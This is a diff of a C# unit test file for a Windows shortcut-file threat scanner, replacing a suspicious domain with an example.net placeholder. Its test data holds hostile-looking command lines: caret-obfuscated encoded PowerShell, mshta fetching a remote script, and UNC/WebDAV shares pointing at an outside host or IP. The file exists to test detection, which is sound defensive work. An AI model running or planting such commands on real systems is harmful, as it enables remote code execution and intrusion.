@@ -34,8 +34,8 @@ public sealed class ShortcutFileTests
     [InlineData(Cmd, "/c p^o^w^e^r^s^h^e^l^l -e^n^c AAAA", "NL-YARA-001")]
     [InlineData(@"C:\Windows\System32\forfiles.exe", "/c calc", "NL-YARA-023")]
     [InlineData(@"C:\Tools\start.exe", "powershell.exe a.ps1", "NL-YARA-023")]
-    [InlineData(@"%ComSpec%", "/c mshta.exe https://files.sign-in.cfd/a", "NL-YARA-002")]
-    [InlineData(@"\\files.sign-in.cfd@SSL\share\a.exe", "", "NL-YARA-022")]
+    [InlineData(@"%ComSpec%", "/c mshta.exe https://files.sign-in.example.net/a", "NL-YARA-002")]
+    [InlineData(@"\\files.sign-in.example.net@SSL\share\a.exe", "", "NL-YARA-022")]
     [InlineData(@"\\45.13.7.9\share\a.pdf", "", "NL-YARA-022")]
     public void CommandOrShare_IsFound(string target, string arguments, string rule)
     {
@@ -99,7 +99,7 @@ public sealed class ShortcutFileTests
     [Theory]
     [InlineData(@"\\DESKTOP-1\Users", 3, ThreatVerdict.Benign)]
     [InlineData(@"\\DESKTOP-1\Users", 2, ThreatVerdict.Unknown)]
-    [InlineData(@"\\files.sign-in.cfd\share", 3, ThreatVerdict.Suspicious)]
+    [InlineData(@"\\files.sign-in.example.net\share", 3, ThreatVerdict.Suspicious)]
     public void ShareOfALocalFolder_IsNothingUnusual(string share, byte kind, ThreatVerdict verdict)
     {
         byte[] local = [.. "C:\\Users\0"u8], network = [.. Encoding.ASCII.GetBytes(share), 0], end = [.. "Ana\\a.pdf\0"u8];
